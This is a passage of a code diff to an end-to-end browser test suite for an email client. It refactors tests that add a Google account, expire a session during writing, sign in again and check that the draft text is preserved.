   const [popup] = await Promise.all([page.waitForEvent('popup'), button('Add Google').click()]);
   await popup.getByRole('link', { name: 'Allow' }).waitFor();
   await page.waitForTimeout(3500);
   await button('Waiting for Google…').waitFor();
   await Promise.all([popup.waitForEvent('close'), popup.getByRole('link', { name: 'Allow' }).click()]);
-  await page.locator('.cloud-section .row', { hasText: 'alex@gmail.example' }).waitFor();
-  await page.keyboard.press('Escape');
+  await w.sees('.page.sets', 'alex@gmail.example');
+  await w.key('Escape', 'Escape');
+  await w.place('inbox');
 });
 
 /** Something is written, and the session ends; returns what was written until the page to sign in came. */
-async function endWriting(words) {
-  await page.locator('body').press('c');
-  await page.locator('.composer .subject input').fill(words);
-  await editor().fill('Not to be lost');
+async function endWriting(name) {
+  await w.write('', name, 'Not to be lost');
   await post('expire');
-  await editor().press('End');
-  await page.keyboard.type(' at all');
+  await w.type(' at all');
   await page.getByRole('heading', { name: 'Sign in again' }).waitFor({ timeout: 8000 });
   // It stands behind the page to sign in, where nothing is drawn.
   const written = (await editor().textContent()).trim();
@@ -1063,8 +1100,8 @@ await step('signed in again at Google, in a window: what was being written is st
   await picture(page, 'again-waiting');
   await Promise.all([popup.waitForEvent('close'), popup.getByRole('link', { name: 'Allow' }).click()]);
   await page.locator('.sign-in-again').waitFor({ state: 'detached' });
-  truth((await page.locator('.composer').innerText()).includes(written), 'the text is gone');
-  await page.locator('.composer').getByRole('button', { name: /discard/i }).first().click();
+  truth((await w.words(OWN)).includes(written), 'the text is gone');
+  await discard();
 });
 
 await step('signed in again at Google in this tab: it is among the drafts', async () => {
@@ -1073,14 +1110,14 @@ await step('signed in again at Google in this tab: it is among the drafts', asyn
   await page.evaluate(() => (window.open = () => null));
   await button('Sign in with Google').click();
   await page.getByRole('link', { name: 'Allow' }).click();
-  await row(4).waitFor();
-  await page.locator('.sidebar button', { hasText: 'Drafts' }).first().click();
-  const draft = page.locator('.list .row', { hasText: 'Kept as a draft' });
-  await draft.waitFor();
+  await nth(4);
+  await w.key('g', 'd');
+  await w.rowSees('Kept as a draft');
   await until(async () => (await commands()).includes('save_draft'), 'the server does not have it', 8000);
-  await draft.click();
-  await until(async () => (await page.locator('.composer').allInnerTexts()).join().includes(written), `"${written}" is gone`);
-  await page.locator('.sidebar button', { hasText: 'Inbox' }).first().click();
+  await w.row('Kept as a draft').click();
+  await until(async () => (await editor().innerText().catch(() => '')).includes(written), `"${written}" is gone`);
+  await w.key('Escape');
+  await w.place('inbox');
 });
 
 // ----- agents ---------------------------------------------------------------------------------------------------------------
